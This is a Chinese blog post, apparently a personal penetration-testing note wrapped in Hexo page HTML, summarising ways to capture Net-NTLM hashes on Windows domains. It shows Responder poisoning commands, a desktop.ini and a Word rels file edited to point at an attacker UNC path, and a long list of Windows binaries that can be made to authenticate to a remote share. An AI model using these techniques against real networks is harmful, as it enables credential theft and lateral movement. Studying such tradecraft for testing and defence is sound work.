@@ -1,0 +1,713 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>获取Net-ntlm hash的常见方法总结 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="内网渗透,域渗透,域渗透,NTLM,哈希," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>获取Net-ntlm hash的常见方法总结</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2022-07-22
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+            内网渗透
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="获取Net-ntlm hash的常见方法总结"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <p>此笔记不记录Net-ntlm 具体的协议认证，只收集总结一些攻击手段。<br>Net-ntlm hash简单了解介绍：Net-ntlm hash的产生是由ntlm 加密而来的,常见用于在内网域中。ntlm 是属于一个嵌入式协议，它的上层协议可以是smb，http,ldap等等协议。<br>捕捉Net ntlm hash 需要受害者主机向攻击发起ntlm请求。以下总结一些收集到的受害者主机向攻击者发起ntlm请求的方法。<br>在此之前需要了解一下 LLMNR与nbns协议：<br>nbns：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">nbns也就是我们常见的netbois 协议全称是:Network Basic Input Output System(网络基本输入输出系统)，该协议是通过137 端口进行通信，支持ipv4，默认开启的，netbios 协议在windows nt 以后的系统都可以使用，该协议</span><br><span class="line">将netbios名称解析为ip地址。</span><br><span class="line">netbios 协议是属于基于广播类型的。</span><br></pre></td></tr></table></figure>
+
+<p>LLMNR：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">LLMNR 全名是： Link-LocalMulticast NameResolution（链路本地多播名称解析），LLMNR协议与ARP协议类型，如果主机A不知道主机B的ip地址，知道主机B的主机名，主机A通过主机名去访问该主机B时，LLMNR协议就会通过多播的形式请求局域网内网的所有主机，最终主机</span><br><span class="line">B收到请求后会返回自己的ip地址。</span><br><span class="line">该协议是基于协议域名系统（DNS）的数据包格式，并支持ipv6。</span><br></pre></td></tr></table></figure>
+
+<p>windows 系统名称解析顺序：本地hosts文件—&gt;dns服务器—-》链路本地多播名称解析与网络基本输入输出系统服务</p>
+<h4 id="1-控制受害者直接访问不存在的主机名"><a href="#1-控制受害者直接访问不存在的主机名" class="headerlink" title="1.控制受害者直接访问不存在的主机名"></a>1.控制受害者直接访问不存在的主机名</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">原理：通过控制受害者主机访问一个不存在的主机名称，使受害者主机与dns服务不能解析该主机名，从而使用netbios协议或者LLMNR协议进行请求。攻击者收到请求后伪装自己是该主机，</span><br><span class="line">并且要求客户端发送Net-ntlm hash进行认证，从而捕捉到Net-ntlm hash</span><br></pre></td></tr></table></figure>
+
+<p>受害者访问不存在主机名：</p>
+<p><img src="/images/notes/081/image-20220722225929000.png" alt="image-20220722225929000"></p>
+<p>kali监听：sudo responder -I eth0 -rPv<br>收到Net-ntlm-hash</p>
+<p><img src="/images/notes/081/image-20220722225929001.png" alt="image-20220722225929001"></p>
+<h4 id="2-打印机漏洞"><a href="#2-打印机漏洞" class="headerlink" title="2. 打印机漏洞"></a>2. 打印机漏洞</h4><h4 id="3、文件夹图标访问"><a href="#3、文件夹图标访问" class="headerlink" title="3、文件夹图标访问"></a>3、文件夹图标访问</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">当windows下的文件夹设置了图标之后，会在文件夹内生成一个desktop.ini 文件，而图标的设置就在desktop.ini 的IconResource设置项中，每当有人访问该文件夹内容时，</span><br><span class="line">都会向该IconResource加载图片配置。</span><br><span class="line"></span><br><span class="line">[.ShellClassInfo]</span><br><span class="line">IconResource=\\192.168.216.128\1,1</span><br></pre></td></tr></table></figure>
+
+<p>desktop.ini属于系统操作文件，默认情况下window不显示操作系统文件，需要在文件夹与搜索显示中设置显示。</p>
+<p><img src="/images/notes/081/image-20220722225929002.png" alt="image-20220722225929002"></p>
+<p>在文件夹的属性中的更改图标，随便设置一个图标都可以生成desktop.ini 文件。</p>
+<p><img src="/images/notes/081/image-20220722225929003.png" alt="image-20220722225929003"></p>
+<p>在desktop的IconResource 指向资源设置为攻击者主机ip，改成UNC 路径。</p>
+<p><img src="/images/notes/081/image-20220722225929004.png" alt="image-20220722225929004"></p>
+<p>攻击者起捕捉Net-ntlm hash 监听：sudo responder -I eth0 -rPv<br>当有用户访问该文件夹时受害者主机就会向指向ip发起UNC资源请求，就会向攻击者主机发起当前用户的Net-ntlm hash。</p>
+<p><img src="/images/notes/081/image-20220722225929005.png" alt="image-20220722225929005"></p>
+<h4 id="同样，在windows10，windows-server-2016-windows-server-2019-上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户-域内是机器用户-也会去访问172-16-100-180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM-Hash，这个可以用来提权（来自谢公子）"><a href="#同样，在windows10，windows-server-2016-windows-server-2019-上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户-域内是机器用户-也会去访问172-16-100-180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM-Hash，这个可以用来提权（来自谢公子）" class="headerlink" title="同样，在windows10，windows server 2016,windows server 2019 上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户(域内是机器用户)也会去访问172.16.100.180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM Hash，这个可以用来提权（来自谢公子）"></a>同样，在windows10，windows server 2016,windows server 2019 上可以通过设置windows账户的头像来指定UNC图片资源为攻击者，在域内可以用普通用户的权限指定一个webadv地址的图片，如果普通用户验证图片通过，那么system用户(域内是机器用户)也会去访问172.16.100.180，并且携带凭据，我们就可以拿到机器用户的Net-NTLM Hash，这个可以用来提权（来自谢公子）</h4><h4 id="还有-scf文件也可以设置NUC资源，同样也可以发起Net-ntlm-hash"><a href="#还有-scf文件也可以设置NUC资源，同样也可以发起Net-ntlm-hash" class="headerlink" title="还有.scf文件也可以设置NUC资源，同样也可以发起Net-ntlm hash"></a>还有.scf文件也可以设置NUC资源，同样也可以发起Net-ntlm hash</h4><h4 id="4、系统命令-访问UNC资源路径获取Net-ntlm-hash"><a href="#4、系统命令-访问UNC资源路径获取Net-ntlm-hash" class="headerlink" title="4、系统命令 访问UNC资源路径获取Net-ntlm hash"></a>4、系统命令 访问UNC资源路径获取Net-ntlm hash</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br></pre></td><td class="code"><pre><span class="line">命令如下：</span><br><span class="line">net.exe use \hostshare</span><br><span class="line">attrib.exe \hostshare</span><br><span class="line">cacls.exe \hostshare</span><br><span class="line">certreq.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">certutil.exe \hostshare</span><br><span class="line">cipher.exe \hostshare</span><br><span class="line">ClipUp.exe -l \hostshare</span><br><span class="line">cmdl32.exe \hostshare</span><br><span class="line">cmstp.exe /s \hostshare</span><br><span class="line">colorcpl.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">comp.exe /N=0 \hostshare \hostshare</span><br><span class="line">compact.exe \hostshare</span><br><span class="line">control.exe \hostshare</span><br><span class="line">convertvhd.exe -source \hostshare -destination \hostshare</span><br><span class="line">Defrag.exe \hostshare</span><br><span class="line">diskperf.exe \hostshare</span><br><span class="line">dispdiag.exe -out \hostshare</span><br><span class="line">doskey.exe /MACROFILE=\hostshare</span><br><span class="line">esentutl.exe /k \hostshare</span><br><span class="line">expand.exe \hostshare</span><br><span class="line">extrac32.exe \hostshare</span><br><span class="line">FileHistory.exe \hostshare #(noisy, pops a gui)</span><br><span class="line">findstr.exe * \hostshare</span><br><span class="line">fontview.exe \hostshare #(noisy, pops an error dialog)</span><br><span class="line">fvenotify.exe \hostshare #(noisy, pops an access denied error)</span><br><span class="line">FXSCOVER.exe \hostshare #(noisy, pops GUI)</span><br><span class="line">hwrcomp.exe -check \hostshare</span><br><span class="line">hwrreg.exe \hostshare</span><br><span class="line">icacls.exe \hostshare</span><br><span class="line">licensingdiag.exe -cab \hostshare</span><br><span class="line">lodctr.exe \hostshare</span><br><span class="line">lpksetup.exe /p \hostshare /s</span><br><span class="line">makecab.exe \hostshare</span><br><span class="line">msiexec.exe /update \hostshare /quiet</span><br><span class="line">msinfo32.exe \hostshare #(noisy, pops a &quot;cannot open&quot; dialog)</span><br><span class="line">mspaint.exe \hostshare #(noisy, invalid path to png error)</span><br><span class="line">msra.exe /openfile \hostshare #(noisy, error)</span><br><span class="line">mstsc.exe \hostshare #(noisy, error)</span><br><span class="line">netcfg.exe -l \hostshare -c p -i foo</span><br></pre></td></tr></table></figure>
+
+<p>如：<br>在受害者三访问攻击者unc资源<br>net use \192.168.216.128\11</p>
+<p><img src="/images/notes/081/image-20220722225929006.png" alt="image-20220722225929006"></p>
+<p>监听结果：</p>
+<p><img src="/images/notes/081/image-20220722225929007.png" alt="image-20220722225929007"></p>
+<h4 id="5、Office-触发Net-ntlm-hash"><a href="#5、Office-触发Net-ntlm-hash" class="headerlink" title="5、Office 触发Net-ntlm hash"></a>5、Office 触发Net-ntlm hash</h4><h4 id="word-文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm-hash"><a href="#word-文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm-hash" class="headerlink" title="word 文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm hash"></a>word 文档可以通过修改插入图片的路径修改为UNC路径，从而使打开的时候触发NUC，向攻击者发送自己的Net-ntlm hash</h4><p>在word文档中随便插入一张图片</p>
+<p><img src="/images/notes/081/image-20220722225929008.jpg" alt="image-20220722225929008"></p>
+<p>使用压缩的方法打开word_rels\目录</p>
+<p><img src="/images/notes/081/image-20220722225929009.png" alt="image-20220722225929009"></p>
+<p>编辑document.xml.rels 文件，在该文件最后的Target设置了图片的相对路径位置</p>
+<p><img src="/images/notes/081/image-20220722225929010.png" alt="image-20220722225929010"></p>
+<p>对Target路径修改为攻击者主机的UNC资源路径，并写上TargetMode 模式，修改保存</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Target=&quot;\\192.168.216.128\image1.png&quot; TargetMode=&quot;External&quot;</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/081/image-20220722225929011.png" alt="image-20220722225929011"></p>
+<p>当打开该word文档时，会触发请求UNC</p>
+<p><img src="/images/notes/081/image-20220722225929012.png" alt="image-20220722225929012"></p>
+<p><img src="/images/notes/081/image-20220722225929013.png" alt="image-20220722225929013"></p>
+<h4 id="可以构造特定的pdf-文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm-hash，从前人的测试来说只有使用Adobe-PDF阅读器阅读恶意的pdf"><a href="#可以构造特定的pdf-文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm-hash，从前人的测试来说只有使用Adobe-PDF阅读器阅读恶意的pdf" class="headerlink" title="可以构造特定的pdf 文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm hash，从前人的测试来说只有使用Adobe PDF阅读器阅读恶意的pdf"></a>可以构造特定的pdf 文件，让pdf文件请求远程smb资源，使受害者主机向攻击者发送Net-ntlm hash，从前人的测试来说只有使用Adobe PDF阅读器阅读恶意的pdf</h4><h4 id="时才能触发。利用条件有限，此不进行测试。"><a href="#时才能触发。利用条件有限，此不进行测试。" class="headerlink" title="时才能触发。利用条件有限，此不进行测试。"></a>时才能触发。利用条件有限，此不进行测试。</h4><h4 id="其他方法"><a href="#其他方法" class="headerlink" title="其他方法"></a>其他方法</h4><h4 id="此外还有通过WPAD-Web-Proxy-Auto-Discovery-Protocol-Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。"><a href="#此外还有通过WPAD-Web-Proxy-Auto-Discovery-Protocol-Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。" class="headerlink" title="此外还有通过WPAD(Web Proxy Auto-Discovery Protocol) Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。"></a>此外还有通过WPAD(Web Proxy Auto-Discovery Protocol) Web代理自动发现协议，XSS，SSRF，XXE一些可以远程请求资源的漏洞进行触发。</h4>
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2022/07/22/%E8%8E%B7%E5%8F%96Net-ntlm%20hash%E7%9A%84%E5%B8%B8%E8%A7%81%E6%96%B9%E6%B3%95%E6%80%BB%E7%BB%93/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+              #域渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/NTLM/">
+              #NTLM
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%93%88%E5%B8%8C/">
+              #哈希
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2022/07/21/%E5%9F%9F%E6%B8%97%E9%80%8F%E6%8A%80%E5%B7%A7Net-NTLM%20hash%20%E6%8D%95%E6%8D%89/" target="_self">域渗透技巧Net-NTLM hash 捕捉</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2022/07/24/Net-ntlm%20hash%20Relay%20%E9%87%8D%E6%94%BE%E6%94%BB%E5%87%BB/" target="_self">Net-ntlm hash Relay 重放攻击</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
